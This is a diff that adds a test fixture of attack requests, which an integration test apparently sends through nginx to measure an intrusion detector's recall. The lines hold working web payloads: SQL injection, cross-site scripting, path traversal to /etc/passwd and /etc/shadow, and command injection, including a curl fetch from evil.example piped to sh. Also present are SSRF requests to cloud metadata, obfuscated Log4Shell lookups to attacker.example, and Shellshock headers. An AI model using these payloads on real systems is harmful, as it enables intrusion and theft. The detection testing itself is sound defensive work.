@@ -1,0 +1,60 @@
+# Attacks sent through a real nginx by tests/integration/real_services.sh.
+# One request per line: TARGET, then optionally a tab and a User-Agent.
+# Each is sent once, from its own address; the test counts how many raise
+# an alert (recall) and fails below the bar set there.
+#
+# SQL injection
+/item?id=1'+OR+'1'='1
+/item?id=1+UNION+SELECT+username,password+FROM+users--
+/item?id=1;DROP+TABLE+users--
+/item?id=1'+AND+SLEEP(5)--+-
+/item?id=1+AND+1=CONVERT(int,(SELECT+@@version))
+/login?user=admin'--&pass=x
+/item?id=-1+UNION+ALL+SELECT+NULL,NULL,concat(0x7e,version())--
+/item?id=1%27%20OR%201%3D1--
+/item?id=1'%20AND%20extractvalue(1,concat(0x5c,(select%20user())))--%20-
+/product?cat=1'+or+'a'='a
+/item?id=1%2527%2520OR%25201%253D1
+/item?id=1/**/UNION/**/SELECT/**/password/**/FROM/**/users
+# Cross-site scripting
+/s?name=<script>alert(1)</script>
+/s?name=%3Cimg%20src%3Dx%20onerror%3Dalert(1)%3E
+/s?name="><svg/onload=alert(1)>
+/s?next=javascript:alert(document.cookie)
+/s?name=<iframe%20src=javascript:alert(1)>
+/s?ref=%3Cbody%20onload%3Dalert(1)%3E
+/s?u=<a%20href="javascript:alert(1)">x</a>
+/s?x=<details%20open%20ontoggle=alert(1)>
+# Path traversal and file inclusion
+/f?file=../../../../etc/passwd
+/f?file=..%2f..%2f..%2fetc%2fpasswd
+/f?file=%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fshadow
+/f?page=..\..\..\windows\win.ini
+/f?file=/etc/passwd
+/f?file=php://filter/convert.base64-encode/resource=index.php
+/app/..;/manager/html
+/f?file=....//....//....//etc/passwd
+/f?file=..%252f..%252f..%252fetc%252fpasswd
+# Command injection
+/ping?host=127.0.0.1;cat+/etc/passwd
+/ping?host=127.0.0.1|id
+/ping?host=$(whoami)
+/ping?host=%60id%60
+/ping?host=127.0.0.1%0aid
+/ping?host=x%26%26curl+http://evil.example/s|sh
+/ping?host=x;${IFS}cat${IFS}/etc/passwd
+# Server-side request forgery to cloud metadata
+/fetch?url=http://169.254.169.254/latest/meta-data/
+/fetch?url=http://2852039166/
+/fetch?url=http://[::ffff:a9fe:a9fe]/
+/fetch?url=http://metadata.google.internal/computeMetadata/v1/
+/fetch?url=http://instance-data/latest/
+/fetch?url=http://0xa9.254.169.254/
+# Log4Shell
+/	${jndi:ldap://attacker.example/a}
+/	${${lower:j}ndi:ldap://attacker.example/a}
+/	${${::-j}${::-n}${::-d}${::-i}:ldap://attacker.example/a}
+/?x=${jndi:dns://attacker.example/a}
+# Shellshock
+/cgi-bin/status	() { :; }; /bin/cat /etc/passwd
+/cgi-bin/status	() { ignored; }; echo vulnerable
